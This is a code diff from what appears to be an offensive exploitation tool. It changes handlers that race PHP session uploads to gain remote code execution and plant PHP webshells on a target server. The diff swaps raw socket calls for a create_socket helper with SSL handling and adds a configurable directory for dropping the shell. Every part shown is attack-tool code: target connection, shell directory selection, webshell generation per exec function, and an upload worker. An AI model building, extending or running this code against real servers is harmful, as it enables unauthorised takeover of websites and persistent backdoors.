@@ -7,7 +7,7 @@ import socket
 import base64
 import time
 import threading
-from lib.connection import SSL_CONTEXT
+from lib.connection import SSL_CONTEXT, create_socket
 from lib.logger import random_string
 from lib.os_shell.base import BaseRceHandler
 
@@ -121,9 +121,10 @@ class SessionNoCleanupHandler(BaseRceHandler):
         )
 
         try:
-            conn = socket.create_connection(
-                (target.domain, target.port),
-                timeout=cfg.timeout)
+            conn = create_socket(
+                target.domain, target.port,
+                timeout=cfg.timeout,
+                target_is_ssl=(target.protocol == 'https'))
             if target.protocol == 'https':
                 conn = SSL_CONTEXT.wrap_socket(
                     conn, server_hostname=target.domain)
@@ -183,8 +184,9 @@ class SessionRaceHandler(BaseRceHandler):
         target = self.config.target.parsed_url
         try:
             start = time.monotonic()
-            conn = socket.create_connection(
-                (target.domain, target.port), timeout=5)
+            conn = create_socket(
+                target.domain, target.port, timeout=5,
+                target_is_ssl=(target.protocol == 'https'))
             rtt = time.monotonic() - start
             conn.close()
             self._fast_network = rtt < self.RTT_THRESHOLD
@@ -194,13 +196,16 @@ class SessionRaceHandler(BaseRceHandler):
         except (OSError, socket.timeout):
             pass
 
-        if self.config.os_type == 'windows':
-            shell_dirs = list(self.SHELL_DIRS_WINDOWS)
+        if self.config.tmp_dir:
+            shell_dirs = [self.config.tmp_dir]
         else:
-            shell_dirs = list(self.SHELL_DIRS_LINUX)
-        if self._save_path in shell_dirs:
-            shell_dirs.remove(self._save_path)
-        shell_dirs.insert(0, self._save_path)
+            if self.config.os_type == 'windows':
+                shell_dirs = list(self.SHELL_DIRS_WINDOWS)
+            else:
+                shell_dirs = list(self.SHELL_DIRS_LINUX)
+            if self._save_path in shell_dirs:
+                shell_dirs.remove(self._save_path)
+            shell_dirs.insert(0, self._save_path)
 
         for func_name in self._get_available_exec_funcs():
             webshell_code = self._php_webshell(
@@ -344,9 +349,10 @@ class SessionRaceHandler(BaseRceHandler):
 
         def upload_worker():
             try:
-                conn = socket.create_connection(
-                    (target.domain, target.port),
-                    timeout=cfg.timeout + 10)
+                conn = create_socket(
+                    target.domain, target.port,
+                    timeout=cfg.timeout + 10,
+                    target_is_ssl=(target.protocol == 'https'))
                 conn.setsockopt(socket.IPPROTO_TCP,
                                 socket.TCP_NODELAY, 1)
                 try:
